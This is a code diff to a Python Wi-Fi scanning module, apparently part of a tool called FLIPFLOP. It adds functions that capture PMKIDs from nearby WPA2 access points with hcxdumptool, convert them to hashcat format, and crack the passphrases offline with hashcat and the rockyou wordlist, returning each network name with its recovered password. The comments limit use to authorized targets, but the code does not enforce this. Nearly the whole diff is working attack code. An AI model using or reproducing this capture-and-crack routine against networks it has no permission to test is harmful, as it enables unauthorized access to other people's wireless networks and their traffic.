@@ -1,8 +1,9 @@
 """Live Wi-Fi scan of nearby access points, for the PC and Pi builds.
 
 Uses the device's own Wi-Fi: NetworkManager (``nmcli``) when present, otherwise
-``iw``. A plain scan of nearby APs needs no extra hardware; monitor-mode capture
-(handshakes) needs a monitor-capable adapter and is not done here.
+``iw``. A plain scan of nearby APs needs no extra hardware. PMKID capture and the
+offline crack (``capture_pmkid`` / ``crack``) need a monitor-capable adapter and
+the hcxtools; they are clientless (no deauth), for authorized targets only.
 
 Phones cannot use this through Termux: Android keeps Wi-Fi scan results behind
 its own framework, out of reach of the Linux user space FLIPFLOP runs in.
@@ -192,3 +193,140 @@ def audit_aps(aps: list["AP"]) -> list[tuple[str, str, str]]:
     order = {"high": 0, "medium": 1, "low": 2, "info": 3}
     findings.sort(key=lambda f: order.get(f[0], 9))
     return findings
+
+
+# --------------------------------------------------------------------------
+# PMKID capture + offline crack (authorized targets only).
+#
+# PMKID is clientless: the AP hands it over on the first association attempt, so
+# there is NO deauthentication and no client is knocked off — which is why we use
+# it instead of the classic 4-way-handshake-via-deauth. Capture needs a monitor-
+# capable adapter + hcxdumptool; the crack is an offline dictionary run (hashcat).
+# Both act on WPA2-PSK you are authorized to test, and the device logs them.
+# --------------------------------------------------------------------------
+_WORDLISTS = ("/usr/share/wordlists/rockyou.txt",
+              "/usr/share/wordlists/rockyou.txt.gz",
+              "/usr/share/seclists/Passwords/Leaked-Databases/rockyou.txt")
+
+
+def _tool(*names: str) -> str | None:
+    for n in names:
+        found = shutil.which(n)
+        if found:
+            return found
+    return None
+
+
+def default_wordlist() -> str | None:
+    """A common system wordlist, if one is installed."""
+    import os
+    for w in _WORDLISTS:
+        if os.path.exists(w):
+            return w
+    return None
+
+
+def _mac(hexstr: str) -> str:
+    h = hexstr.strip().lower()
+    if len(h) == 12 and all(c in "0123456789abcdef" for c in h):
+        return ":".join(h[i:i + 2] for i in range(0, 12, 2)).upper()
+    return hexstr
+
+
+def _essid(hexstr: str) -> str:
+    try:
+        return bytes.fromhex(hexstr).decode("utf-8", "replace") or "(숨김)"
+    except ValueError:
+        return hexstr
+
+
+def _parse_22000(path: str) -> list[tuple[str, str]]:
+    """Distinct (BSSID, ESSID) captured, from a hashcat 22000 hash file.
+    Line: WPA*01*PMKID*MAC_AP*MAC_STA*ESSID_hex*... (PMKID) or WPA*02*... (EAPOL)."""
+    import os
+    targets: list[tuple[str, str]] = []
+    if not os.path.exists(path):
+        return targets
+    try:
+        with open(path, encoding="utf-8", errors="replace") as fh:
+            for line in fh:
+                p = line.strip().split("*")
+                if len(p) >= 6 and p[0].upper().startswith("WPA"):
+                    t = (_mac(p[3]), _essid(p[5]))
+                    if t not in targets:
+                        targets.append(t)
+    except OSError:
+        pass
+    return targets
+
+
+def capture_pmkid(iface: str | None = None, seconds: int = 25) -> tuple[str, list[tuple[str, str]]]:
+    """Capture PMKIDs for `seconds` (clientless, no deauth) and convert to a
+    hashcat 22000 file. Returns (hashfile, [(bssid, essid), …]). Needs root +
+    a monitor-capable adapter. Authorized targets only; the caller logs it."""
+    import os
+    import tempfile
+    dump = _tool("hcxdumptool")
+    if not dump:
+        raise WifiError("hcxdumptool이 없습니다 (apt install hcxdumptool) — 모니터 가능한 어댑터 필요.")
+    iface = iface or _iw_iface()
+    if not iface:
+        raise WifiError("와이파이 인터페이스를 찾지 못했습니다.")
+    work = tempfile.mkdtemp(prefix="ff-wifi-")
+    pcap = os.path.join(work, "cap.pcapng")
+    hashf = os.path.join(work, "cap.22000")
+    # --disable_deauthentication keeps it clientless (PMKID only, no client kicked off)
+    cmd = ["timeout", str(seconds), dump, "-i", iface, "-w", pcap,
+           "--disable_deauthentication"]
+    try:
+        _run(cmd, timeout=seconds + 15)
+    except subprocess.TimeoutExpired:
+        pass                                      # the timeout wrapper is the normal stop
+    except OSError as exc:
+        raise WifiError(str(exc)) from None
+    if not os.path.exists(pcap) or os.path.getsize(pcap) == 0:
+        raise WifiError("캡처 실패 — 모니터 가능한 어댑터와 루트 권한을 확인하세요.")
+    conv = _tool("hcxpcapngtool")
+    if not conv:
+        raise WifiError("hcxpcapngtool이 없습니다 (apt install hcxtools).")
+    try:
+        _run([conv, "-o", hashf, pcap], timeout=60)
+    except OSError as exc:
+        raise WifiError(str(exc)) from None
+    return hashf, _parse_22000(hashf)
+
+
+def _parse_cracked(text: str) -> list[tuple[str, str]]:
+    out: list[tuple[str, str]] = []
+    for line in text.splitlines():
+        line = line.strip()
+        if not line or ":" not in line:
+            continue
+        hashline, pw = line.rsplit(":", 1)
+        p = hashline.split("*")
+        essid = _essid(p[5]) if len(p) >= 6 else "?"
+        out.append((essid, pw))
+    return out
+
+
+def crack(hashfile: str, wordlist: str | None = None, timeout: int = 1800) -> list[tuple[str, str]]:
+    """Offline dictionary crack of a 22000 hash file with hashcat (mode 22000).
+    Returns [(essid, password), …] for what cracked. Authorized use only."""
+    import os
+    if not os.path.exists(hashfile) or os.path.getsize(hashfile) == 0:
+        raise WifiError("해시가 없습니다 — 먼저 PMKID를 캡처하세요.")
+    wordlist = wordlist or default_wordlist()
+    if not wordlist or not os.path.exists(wordlist):
+        raise WifiError("워드리스트가 없습니다 (예: rockyou.txt)를 준비하세요.")
+    hc = _tool("hashcat")
+    if not hc:
+        raise WifiError("hashcat이 없습니다 (apt install hashcat).")
+    try:
+        _run([hc, "-m", "22000", "-a", "0", "--potfile-disable", "--quiet",
+              hashfile, wordlist], timeout=timeout)
+        show = _run([hc, "-m", "22000", "--show", "--quiet", hashfile], timeout=60)
+    except subprocess.TimeoutExpired:
+        raise WifiError("크랙 시간 초과 — 더 작은 워드리스트로 시도하세요.") from None
+    except OSError as exc:
+        raise WifiError(str(exc)) from None
+    return _parse_cracked(show.stdout)
